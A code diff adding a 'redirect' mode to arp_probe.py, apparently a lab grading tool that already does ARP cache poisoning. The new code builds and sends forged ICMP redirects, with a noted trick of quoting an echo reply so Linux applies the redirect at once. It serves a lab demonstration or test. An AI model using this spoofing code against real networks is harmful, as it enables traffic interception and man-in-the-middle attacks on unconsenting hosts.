@@ -6,7 +6,7 @@
 #
 # usage: arp_probe.py <urlsafe-base64 of a JSON spec>
 #
-# Three modes, one JSON spec each:
+# Four modes, one JSON spec each:
 #
 #   spoof  — send one or more forged ARP replies (cache poisoning demonstration / test):
 #            claim that `claim_ip` is at `as_mac`, sent to `target_ip` (ethernet unicast to
@@ -23,6 +23,17 @@
 #   sniff  — capture the ARP frames seen on the interface for `seconds`:
 #       {"mode": "sniff", "iface": "eth0", "seconds": 5.0}
 #
+#   redirect — send forged ICMP redirects (type 5, code 1: host) to `target_ip` (ethernet
+#            unicast to `target_mac`), as if from its gateway `gateway_ip`: "to reach
+#            `destination`, go through `new_gateway`".  The datagram quoted in the redirect is
+#            an ICMP echo *reply* `target_ip` -> `destination`: Linux hands a redirect quoting an
+#            echo request to the ping socket of that id (none: ignored), but applies one quoting
+#            an echo reply at once (icmp_err() -> ipv4_redirect(); measured on 6.12, 2026-12-10).
+#            Built whole in the frame: the sender needs no IP address.
+#       {"mode": "redirect", "iface": "eth0", "target_ip": "...", "target_mac": "aa:bb:...",
+#        "gateway_ip": "...", "new_gateway": "...", "destination": "...", "count": 2,
+#        "interval": 0.2}
+#
 # Everything the spec carries must depend on lab data only, so the grader runs the same
 # command on every evaluation pass.  No lease, no state is ever committed on the victim
 # beyond the single forged reply, which the grader undoes by flushing the victim's cache.
@@ -37,6 +48,10 @@ import sys
 import time
 
 ETH_P_ARP = 0x0806
+ETH_P_IP = 0x0800
+ICMP_ECHO_REPLY = 0
+ICMP_REDIRECT = 5
+ICMP_REDIRECT_HOST = 1
 ETH_P_ALL = 0x0003
 ARP_HTYPE_ETHERNET = 0x0001
 ARP_PTYPE_IPV4 = 0x0800
@@ -96,6 +111,53 @@ def parse_arp(frame):
         }
     except (struct.error, IndexError, OSError):
         return None
+
+
+def _checksum(data):
+    """The internet checksum (RFC 1071) of *data*."""
+    if len(data) % 2:
+        data += b'\0'
+    total = sum(struct.unpack(f'!{len(data) // 2}H', data))
+    total = (total >> 16) + (total & 0xffff)
+    total += total >> 16
+    return (~total) & 0xffff
+
+
+def _ipv4_header(src, dst, proto, payload_len, ident, ttl=64):
+    header = struct.pack('!BBHHHBBH4s4s', 0x45, 0, 20 + payload_len, ident, 0, ttl, proto, 0,
+                         socket.inet_aton(src), socket.inet_aton(dst))
+    return header[:10] + struct.pack('!H', _checksum(header)) + header[12:]
+
+
+def _icmp(icmp_type, code, rest, payload=b''):
+    message = struct.pack('!BBH', icmp_type, code, 0) + rest + payload
+    return message[:2] + struct.pack('!H', _checksum(message)) + message[4:]
+
+
+def build_redirect(src_mac, target_mac, gateway_ip, target_ip, new_gateway, destination):
+    """An ethernet frame to *target_mac* holding an ICMP redirect from *gateway_ip* to *target_ip*:
+    reach *destination* through *new_gateway* (quoting an echo reply *target_ip* -> *destination*)."""
+    quoted = _icmp(ICMP_ECHO_REPLY, 0, struct.pack('!HH', 0x5352, 1))
+    inner = _ipv4_header(target_ip, destination, 1, len(quoted), 0x5352) + quoted
+    redirect = _icmp(ICMP_REDIRECT, ICMP_REDIRECT_HOST, socket.inet_aton(new_gateway), inner)
+    packet = _ipv4_header(gateway_ip, target_ip, 1, len(redirect), 0x5353) + redirect
+    return target_mac + src_mac + struct.pack('!H', ETH_P_IP) + packet
+
+
+def parse_redirect(frame):
+    """``{'gateway_ip', 'target_ip', 'new_gateway', 'destination'}`` of an ICMP redirect frame
+    (``None`` for anything else)."""
+    if len(frame) < 14 + 20 + 8 + 20 or struct.unpack('!H', frame[12:14])[0] != ETH_P_IP:
+        return None
+    ip = frame[14:]
+    ihl = (ip[0] & 0x0f) * 4
+    if ip[9] != 1 or ip[ihl] != ICMP_REDIRECT:
+        return None
+    icmp = ip[ihl:]
+    inner = icmp[8:]
+    return {'gateway_ip': socket.inet_ntoa(ip[12:16]), 'target_ip': socket.inet_ntoa(ip[16:20]),
+            'code': icmp[1], 'new_gateway': socket.inet_ntoa(icmp[4:8]),
+            'destination': socket.inet_ntoa(inner[16:20])}
 
 
 def _open(iface, proto):
@@ -176,7 +238,27 @@ def do_sniff(spec, errors):
         sock.close()
 
 
-MODES = {'spoof': do_spoof, 'query': do_query, 'sniff': do_sniff}
+def do_redirect(spec, errors):
+    iface = spec['iface']
+    target_mac = _mac_bytes(spec['target_mac'])
+    count = int(spec.get('count', DEFAULT_COUNT))
+    interval = float(spec.get('interval', DEFAULT_INTERVAL))
+    sock = _open(iface, ETH_P_IP)
+    try:
+        src_mac = sock.getsockname()[4][:6]
+        frame = build_redirect(src_mac, target_mac, spec['gateway_ip'], spec['target_ip'],
+                               spec['new_gateway'], spec['destination'])
+        for n in range(count):
+            sock.send(frame)
+            if n + 1 < count:
+                time.sleep(interval)
+        return {'sent': count, 'target_ip': spec['target_ip'], 'gateway_ip': spec['gateway_ip'],
+                'new_gateway': spec['new_gateway'], 'destination': spec['destination']}
+    finally:
+        sock.close()
+
+
+MODES = {'spoof': do_spoof, 'query': do_query, 'sniff': do_sniff, 'redirect': do_redirect}
 
 
 def main(argv):
